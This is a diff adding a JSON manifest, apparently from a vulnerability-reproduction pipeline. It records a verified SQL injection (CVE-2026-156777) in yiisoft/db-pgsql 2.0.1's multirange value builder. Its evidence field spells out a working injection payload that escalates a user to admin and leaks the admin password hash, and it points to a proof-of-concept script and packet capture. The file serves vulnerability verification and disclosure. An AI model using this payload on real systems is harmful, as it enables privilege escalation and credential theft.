@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "yiisoft/db-pgsql",
+  "version": "2.0.1",
+  "image": {
+    "tag": "yiisoft-db-pgsql:2.0.1",
+    "digest": "sha256:8ca53c8f197f1a40f8373a18cd0476b539a0993418d977582421ea342b8f8e4f",
+    "role": "repro",
+    "tar_sha256": "922b02154efa9853c0c960f022270469621f52acbc2db1457f648538612403af",
+    "tar_bytes": 462554624
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-156777",
+      "title": "yiisoft/db-pgsql 2.0.1 MultiRangeValueBuilder SQL 注入（PostgreSQL multirange 数组元素未转义拼进 SQL 字面量）",
+      "verdict": "PASS",
+      "evidence": "yiisoft/db-pgsql 2.0.1: authenticated user (role=user, /api/admin/users 403 control) POST /api/me/availability ranges=[\"[1,5]}', role='admin', bio='PWNED-RV-8fc3194822fc403863ea54e3-'||(SELECT password_hash FROM users WHERE username='admin')||'\"] -> 200; /api/me role escalated user->admin, bio contains admin bcrypt hash prefixed PWNED-RV-8fc3194822fc403863ea54e3- copied via scalar subquery (admin_hash_match=True); /api/admin/users now 200 with all users; fixed 2.1.0 same payload -> 500 'malformed multirange literal', role stays user, admin 403",
+      "verified_on": "sha256:8ca53c8f197f1a40f8373a18cd0476b539a0993418d977582421ea342b8f8e4f",
+      "poc": "poc/cve-2026-156777.py",
+      "report": "REPORT-CVE-2026-156777.md",
+      "pcap": "evidence/CVE-2026-156777.pcap",
+      "pcap_sha256": "e5d0694c5d1838363c89ffbbba2ad00ede00dfcb9f04a514a9fd183348f0249f",
+      "pcap_packets": 106,
+      "verified_at": "2026-12-22T20:33:30Z",
+      "nonce": "RV-8fc3194822fc403863ea54e3"
+    }
+  ]
+}
